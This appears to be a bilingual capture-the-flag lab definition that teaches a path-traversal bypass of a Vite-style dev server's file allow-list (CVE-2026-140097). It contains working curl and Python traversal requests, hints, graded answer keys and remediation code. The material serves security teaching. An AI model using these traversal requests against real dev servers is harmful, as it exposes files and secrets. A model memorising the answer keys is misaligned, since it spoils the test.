@@ -1,0 +1,298 @@
+id: news-vite
+path: web
+area: web
+level: difficile
+score: 7
+order: 13
+tags: [allowlist-bypass, path-restriction, dev-server, secure-config, cve]
+guides: [web-recon, metodo, report]
+cwes: [116]
+cves: ["CVE-2026-140097"]
+title: {it: "News · Dev server Vite: allow-list dei file aggirata (lettura file)", en: "News · Vite dev server: file allow-list bypass (file read)"}
+summary:
+  it: "Un dev server in stile Vite limita correttamente `GET /src/<nome>` alla radice del progetto `/app/public` (una allow-list) e rifiuta con 403 i percorsi che ne escono. Ma la route dei moduli virtuali `GET /@id/__vite-browser-external:<suffisso>` si fida del suffisso derivato dalla richiesta: non canonicalizza il percorso risolto né lo ricontrolla contro la allow-list prima di aprirlo, così legge un file fuori dalla radice. Riproduce CVE-2026-140097 (CWE-116)."
+  en: "A Vite-style dev server correctly limits `GET /src/<name>` to the project root `/app/public` (an allow-list) and refuses out-of-root paths with 403. But the virtual-module route `GET /@id/__vite-browser-external:<suffix>` trusts the request-derived suffix: it neither canonicalizes the resolved path nor re-checks it against the allow-list before opening it, so it reads a file outside the root. Reproduces CVE-2026-140097 (CWE-116)."
+lesson:
+  it: |
+    ## Che cos'è l'allow-list di un dev server
+    Un **dev server** (server di sviluppo) serve al browser i file sorgente di un progetto mentre
+    programmi. La regola di sicurezza fondamentale è semplice: deve servire file **solo** dalla
+    **radice del progetto**. Questa radice è una **allow-list** — l'unica area del filesystem
+    da cui è lecito leggere. In questo laboratorio la radice è `/app/public`.
+
+    ## Come deve funzionare il controllo
+    Il nome del file che arriva nella richiesta è **derivato dall'utente**: non ci si può fidare
+    di esso così com'è. Il controllo corretto fa tre cose, in quest'ordine:
+    1. **risolve** il nome rispetto alla radice (`/app/public` + nome);
+    2. **canonicalizza** il percorso risolto (elimina `..`, `.`, symlink: `realpath`);
+    3. **ricontrolla** che il percorso canonico sia ancora **dentro** la radice, *prima* di aprire il file.
+
+    Se il percorso canonico esce dalla radice, la richiesta è rifiutata con **403**. Nel laboratorio
+    la route `GET /src/<nome>` fa esattamente questo: `GET /src/../data/token.txt` viene rifiutata,
+    perché il percorso risolto (`/app/data/token.txt`) non è dentro `/app/public`. **Qui il
+    controllo funziona.**
+
+    ## Dove nasce il difetto (CWE-116)
+    Accanto ai file normali, un dev server in stile Vite ha delle route per i **moduli virtuali** —
+    identificatori interni come `/@id/__vite-browser-external:<suffisso>`. Il difetto di
+    **CVE-2026-140097** è che questa route tratta come fidato il **suffisso derivato dalla
+    richiesta**: lo risolve rispetto alla radice e **apre il file** senza rifare i passi 2 e 3. Cioè
+    **non canonicalizza il percorso risolto e non lo ricontrolla contro la allow-list**. Un suffisso che
+    esce dalla radice (`../data/token.txt`) viene quindi servito lo stesso. La stessa allow-list che
+    protegge `/src/` qui non viene applicata: **un controllo applicato a una sola route non è un
+    controllo**.
+
+    ## Perché conta il percorso *risolto*
+    Controllare la stringa in ingresso non basta: `..`, i symlink e le codifiche possono far puntare un
+    identificatore apparentemente innocuo fuori dalla radice. Per questo il controllo va fatto **sul
+    percorso risolto / canonico**, non sull'input grezzo, e **prima** di aprire il file. È
+    esattamente la differenza fra le due route del laboratorio.
+
+    ## CVE-2026-140097 (inquadramento)
+    La vulnerabilità descrive una **configurazione debole della allow-list** del dev server Vite
+    (CWE-116): un identificatore di modulo derivato dalla richiesta non viene canonicalizzato e
+    ricontrollato contro la radice del progetto prima che il file venga aperto, così il server serve
+    file fuori dalla radice. La lezione di metodo: **configura e verifica il controllo** — radice
+    esplicita, canonicalizzazione e re-check su *ogni* route che apre file.
+
+    ## Come si riconosce / da terminale
+    ```
+    curl -s http://10.66.52.10/                        # home: dichiara la radice /app/public e le route
+    curl -s http://10.66.52.10/src/main.js             # modulo servito dalla radice (ok)
+    curl -s -o /dev/null -w '%{http_code}\n' --path-as-is \
+      http://10.66.52.10/src/../data/token.txt         # 403: il controllo blocca fuori radice
+    ```
+  en: |
+    ## What a dev server's allow-list is
+    A **dev server** (development server) serves a project's source files to the browser while you code.
+    Its one fundamental security rule is simple: it must serve files **only** from the **project root**.
+    That root is an **allow-list** — the only area of the filesystem it may read from. In this lab the
+    root is `/app/public`.
+
+    ## How the control is supposed to work
+    The file name that arrives in the request is **user-derived**: it cannot be trusted as-is. The correct
+    control does three things, in this order:
+    1. **resolve** the name against the root (`/app/public` + name);
+    2. **canonicalize** the resolved path (strip `..`, `.`, symlinks: `realpath`);
+    3. **re-check** that the canonical path is still **inside** the root, *before* opening the file.
+
+    If the canonical path leaves the root, the request is refused with **403**. In the lab the
+    `GET /src/<name>` route does exactly this: `GET /src/../data/token.txt` is refused, because the
+    resolved path (`/app/data/token.txt`) is not inside `/app/public`. **Here the control works.**
+
+    ## Where the flaw comes from (CWE-116)
+    Alongside normal files, a Vite-style dev server has routes for **virtual modules** — internal
+    identifiers like `/@id/__vite-browser-external:<suffix>`. The flaw in **CVE-2026-140097** is that this
+    route treats the **request-derived suffix** as trusted: it resolves it against the root and **opens
+    the file** without redoing steps 2 and 3. That is, it **does not canonicalize the resolved path and
+    does not re-check it against the allow-list**. A suffix that leaves the root (`../data/token.txt`) is
+    therefore served anyway. The very allow-list that protects `/src/` is not enforced here: **a control
+    applied on a single route is not a control**.
+
+    ## Why the *resolved* path is what matters
+    Checking the input string is not enough: `..`, symlinks and encodings can make a seemingly innocent
+    identifier point outside the root. That is why the check must be done **on the resolved / canonical
+    path**, not on the raw input, and **before** opening the file. That is exactly the difference between
+    the lab's two routes.
+
+    ## CVE-2026-140097 (framing)
+    The vulnerability describes a **weak allow-list configuration** in the Vite dev server (CWE-116): a
+    request-derived module identifier is not canonicalized and re-checked against the project root before
+    the file is opened, so the server serves files outside the root. The method lesson: **configure and
+    verify the control** — an explicit root, canonicalization and a re-check on *every* route that
+    opens files.
+
+    ## How to spot it / from the terminal
+    ```
+    curl -s http://10.66.52.10/                        # home: states the /app/public root and the routes
+    curl -s http://10.66.52.10/src/main.js             # module served from the root (ok)
+    curl -s -o /dev/null -w '%{http_code}\n' --path-as-is \
+      http://10.66.52.10/src/../data/token.txt         # 403: the control blocks out-of-root
+    ```
+briefing:
+  it: |
+    La sezione **news** della piattaforma ha segnalato **CVE-2026-140097** (CWE-116): un **dev server**
+    in stile Vite serve file oltre la radice del progetto a causa di una **allow-list configurata male**.
+    Questo laboratorio la riproduce in modo fedele ma generico, per imparare a **configurare e
+    verificare** il controllo nel modo giusto.
+
+    Sul banco di sviluppo di un cliente, un piccolo **dev server** è raggiungibile per errore su
+    **http://10.66.52.10/**. La radice del progetto (l'unica area che dovrebbe servire — la
+    allow-list) è **`/app/public`**.
+
+    Due comportamenti a confronto:
+    1. `GET /src/<nome>` serve i file **solo** da `/app/public`: un percorso che esce dalla radice viene
+       rifiutato con **403**. Qui il controllo funziona.
+    2. `GET /@id/__vite-browser-external:<suffisso>` è la route dei **moduli virtuali**: si fida del
+       suffisso derivato dalla richiesta e **non ricontrolla** il percorso risolto contro la allow-list.
+
+    Obiettivi:
+    1. verifica che il controllo corretto blocchi con **403** un percorso fuori radice su `/src/`;
+    2. usa la route dei moduli virtuali per leggere il file riservato **`/app/data/token.txt`** (flag
+       `fileread`), che sta **fuori** da `/app/public`, facendone comparire il contenuto nella risposta;
+    3. indica **che cosa** il server ha omesso di fare al percorso derivato, il **nome** del controllo e
+       **dove** va applicato il fix.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    The platform's **news** section flagged **CVE-2026-140097** (CWE-116): a Vite-style **dev server**
+    serves files beyond the project root because of a **misconfigured allow-list**. This lab reproduces it
+    faithfully but generically, so you learn to **configure and verify** the control correctly.
+
+    On a customer's development box a small **dev server** is reachable by mistake at
+    **http://10.66.52.10/**. The project root (the only area it should serve — the allow-list) is
+    **`/app/public`**.
+
+    Two behaviours to contrast:
+    1. `GET /src/<name>` serves files **only** from `/app/public`: a path that leaves the root is refused
+       with **403**. Here the control works.
+    2. `GET /@id/__vite-browser-external:<suffix>` is the **virtual-module** route: it trusts the
+       request-derived suffix and **does not re-check** the resolved path against the allow-list.
+
+    Goals:
+    1. verify that the correct control blocks an out-of-root path on `/src/` with **403**;
+    2. use the virtual-module route to read the confidential file **`/app/data/token.txt`** (flag
+       `fileread`), which sits **outside** `/app/public`, making its content appear in the response;
+    3. state **what** the server failed to do to the derived path, the **name** of the control and
+       **where** the fix belongs.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.52.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: devserver, ips: {lan: 10.66.52.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: fileread, title: {it: "File fuori radice letto aggirando la allow-list del dev server", en: "Out-of-root file read bypassing the dev-server allow-list"}, points: 55, host: web, path: /app/data/token.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: omissione, points: 5, prompt: {it: "Che cosa ha omesso di fare il server all'identificatore derivato dalla richiesta, prima di aprire il file?", en: "What did the server fail to do to the request-derived identifier before opening the file?"}, answers: ["canonicalizzare e ricontrollare", "canonicalize and re-check", "canonicalizzare", "canonicalize", "normalizzare", "normalize", "validare", "re:canonical|re.?check|valid|normaliz|canonicalizz|normalizz"]}
+  - {id: controllo, points: 5, prompt: {it: "Come si chiama il controllo che dovrebbe limitare quali file il dev server può servire (alla radice del progetto)?", en: "What is the name of the control that should restrict which files the dev server may serve (to the project root)?"}, answers: ["allow-list", "allowlist", "allow list", "lista di permessi", "radice del progetto", "project root", "re:allow.?list|allowlist|root"]}
+  - {id: dove, points: 5, prompt: {it: "Dove va applicato il controllo di sicurezza per correggere il difetto?", en: "Where must the security check be applied to fix the flaw?"}, answers: ["sul percorso risolto", "sul path risolto", "dopo aver risolto il percorso", "on the resolved path", "after canonicalization", "re:resolved|canonical|dopo.*risol"]}
+hints:
+  - {cost: 2, text: {it: "Le richieste normali a `GET /src/<nome>` sono limitate alla radice del progetto `/app/public`: un percorso che esce dalla radice è rifiutato con 403. Qui il controllo funziona — provalo con `GET /src/../data/token.txt`.", en: "Normal `GET /src/<name>` requests are limited to the project root `/app/public`: a path that leaves the root is refused with 403. Here the control works — try it with `GET /src/../data/token.txt`."}}
+  - {cost: 3, text: {it: "Esiste però la route dei moduli virtuali `GET /@id/__vite-browser-external:<suffisso>`: si fida del suffisso derivato dalla richiesta e non ricontrolla il percorso risolto contro la allow-list prima di aprire il file.", en: "But there is the virtual-module route `GET /@id/__vite-browser-external:<suffix>`: it trusts the request-derived suffix and does not re-check the resolved path against the allow-list before opening the file."}}
+  - {cost: 5, text: {it: "Fai puntare il suffisso fuori dalla radice: `GET /@id/__vite-browser-external:../data/token.txt`. Il server risolve `/app/public/../data/token.txt` e restituisce `/app/data/token.txt`, cioè il token, che sta fuori da `/app/public`. Con curl usa `--path-as-is` perché `..` non venga compresso dal client.", en: "Point the suffix outside the root: `GET /@id/__vite-browser-external:../data/token.txt`. The server resolves `/app/public/../data/token.txt` and returns `/app/data/token.txt`, i.e. the token, which sits outside `/app/public`. With curl use `--path-as-is` so `..` is not collapsed by the client."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    La home (`GET /`) descrive un **dev server**: la radice del progetto è `/app/public` e i moduli
+    si servono con `GET /src/<nome>` (ad es. `GET /src/main.js`). È citata anche una route per i
+    **moduli virtuali**: `GET /@id/__vite-browser-external:<suffisso>`.
+
+    Verifica prima che il controllo corretto **funzioni**: un percorso che esce dalla radice su `/src/`
+    è rifiutato con **403**.
+    ```
+    curl -s -o /dev/null -w '%{http_code}\n' --path-as-is \
+      http://10.66.52.10/src/../data/token.txt         # -> 403
+    ```
+
+    ## 2. La richiesta documentata che restituisce il token
+    La route dei moduli virtuali si fida del suffisso derivato dalla richiesta e non ricontrolla il
+    percorso risolto. Fai puntare il suffisso fuori dalla radice, al token:
+
+    **curl** (con `--path-as-is`, così `..` non viene compresso dal client):
+    ```
+    curl -s --path-as-is 'http://10.66.52.10/@id/__vite-browser-external:../data/token.txt'
+    ```
+    **python (equivalente; http.client non comprime `..`):**
+    ```python
+    import http.client
+    c = http.client.HTTPConnection("10.66.52.10", 80, timeout=5)
+    c.request("GET", "/@id/__vite-browser-external:../data/token.txt")
+    print(c.getresponse().read().decode())
+    ```
+    Il server risolve `/app/public/../data/token.txt`, apre `/app/data/token.txt` e ne restituisce il
+    contenuto: è la flag `fileread`. È l'UNICO file fuori radice del laboratorio; nessun altro
+    segreto e nessun file di sistema è coinvolto.
+
+    ## 3. Rimedio (il messaggio principale)
+    Il difetto non è "il token era leggibile": è che **la allow-list non è stata applicata
+    sul percorso risolto**. Si corregge rendendo la route dei moduli virtuali identica, come controllo,
+    alla route `/src/`:
+    - **canonicalizza il percorso risolto e ricontrollalo contro la allow-list PRIMA di aprire il file**
+      (gli stessi passi del controllo corretto):
+      ```python
+      import os
+      ROOT = "/app/public"
+      target = os.path.realpath(os.path.join(ROOT, suffix))        # canonicalizza il risolto
+      root = os.path.realpath(ROOT)
+      if target != root and not target.startswith(root + os.sep):  # re-check allow-list
+          return forbidden_403()                                   # fuori radice -> rifiuta
+      open(target, "rb")                                           # solo ora apri
+      ```
+    - applica il controllo nel **punto comune** in cui si apre un file, così vale per *tutte* le
+      route, non solo per `/src/`;
+    - **vincola il dev server a `localhost`** (bind su `127.0.0.1`) e **non esporlo mai su una rete**:
+      è uno strumento di sviluppo, non un server di produzione;
+    - **tieni i segreti fuori da qualsiasi albero servito**: `token.txt` non dovrebbe stare dove un
+      errore di path può raggiungerlo.
+
+    ## 4. Nel report
+    - **Configurazione debole della allow-list / path-restriction** (CWE-116, CVE-2026-140097): un
+      identificatore di modulo derivato dalla richiesta è stato risolto e aperto **senza
+      canonicalizzare il percorso e senza ricontrollarlo contro la radice del progetto**.
+    - Il controllo corretto esiste già su `/src/` (realpath + containment, 403 fuori radice): il fix
+      è **applicare lo stesso controllo** alla route dei moduli virtuali, sul percorso risolto, prima
+      di aprire.
+    - Difesa in profondità: bind su localhost, nessuna esposizione di rete, segreti fuori dagli
+      alberi serviti, minimo privilegio del processo.
+  en: |
+    ## 1. Recon
+    The home page (`GET /`) describes a **dev server**: the project root is `/app/public` and modules are
+    served with `GET /src/<name>` (e.g. `GET /src/main.js`). It also mentions a **virtual-module** route:
+    `GET /@id/__vite-browser-external:<suffix>`.
+
+    First verify that the correct control **works**: a path that leaves the root on `/src/` is refused
+    with **403**.
+    ```
+    curl -s -o /dev/null -w '%{http_code}\n' --path-as-is \
+      http://10.66.52.10/src/../data/token.txt         # -> 403
+    ```
+
+    ## 2. The single documented request that returns the token
+    The virtual-module route trusts the request-derived suffix and does not re-check the resolved path.
+    Point the suffix outside the root, at the token:
+
+    **curl** (with `--path-as-is`, so `..` is not collapsed by the client):
+    ```
+    curl -s --path-as-is 'http://10.66.52.10/@id/__vite-browser-external:../data/token.txt'
+    ```
+    **python (equivalent; http.client does not collapse `..`):**
+    ```python
+    import http.client
+    c = http.client.HTTPConnection("10.66.52.10", 80, timeout=5)
+    c.request("GET", "/@id/__vite-browser-external:../data/token.txt")
+    print(c.getresponse().read().decode())
+    ```
+    The server resolves `/app/public/../data/token.txt`, opens `/app/data/token.txt` and returns its
+    content: that is the `fileread` flag. It is the ONLY out-of-root file in the lab; no other secret and
+    no system file is involved.
+
+    ## 3. Remediation (the main message)
+    The flaw is not "the token was readable": it is that **the allow-list was not enforced on the resolved
+    path**. Fix it by making the virtual-module route's control identical to the `/src/` route's:
+    - **canonicalize the resolved path and re-check it against the allow-list BEFORE opening the file**
+      (the same steps as the correct control):
+      ```python
+      import os
+      ROOT = "/app/public"
+      target = os.path.realpath(os.path.join(ROOT, suffix))        # canonicalize the resolved path
+      root = os.path.realpath(ROOT)
+      if target != root and not target.startswith(root + os.sep):  # re-check allow-list
+          return forbidden_403()                                   # out of root -> refuse
+      open(target, "rb")                                           # only now open
+      ```
+    - apply the check at the **common point** where a file is opened, so it covers *all* routes, not just
+      `/src/`;
+    - **bind the dev server to `localhost`** (bind `127.0.0.1`) and **never expose it to a network**: it
+      is a development tool, not a production server;
+    - **keep secrets out of any served tree**: `token.txt` should not live anywhere a path mistake can
+      reach it.
+
+    ## 4. In the report
+    - **Weak allow-list / path-restriction configuration** (CWE-116, CVE-2026-140097): a request-derived
+      module identifier was resolved and opened **without canonicalizing the path and without re-checking
+      it against the project root**.
+    - The correct control already exists on `/src/` (realpath + containment, 403 out-of-root): the fix is
+      to **apply the same control** to the virtual-module route, on the resolved path, before opening.
+    - Defence in depth: bind to localhost, no network exposure, secrets outside served trees, least
+      privilege for the process.
